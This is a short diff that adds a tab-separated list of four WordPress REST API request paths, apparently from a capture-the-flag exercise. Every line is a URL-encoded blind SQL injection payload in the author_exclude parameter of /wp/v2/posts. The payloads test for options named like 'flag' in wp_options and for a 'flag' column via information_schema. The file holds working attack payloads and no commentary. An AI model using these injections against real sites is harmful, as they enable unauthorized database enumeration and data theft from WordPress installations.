@@ -1,0 +1,4 @@
+up	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25FLAG%25')%3E0--%20-
+up2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25'%20AND%20option_name%20NOT%20LIKE%20'%25pingback%25')%3E0--%20-
+up3	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20BINARY%20option_name%20LIKE%20'%25FLAG%25')%3E0--%20-
+col	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20table_name%3D'wp_options'%20AND%20column_name%3D'flag')%3E0--%20-
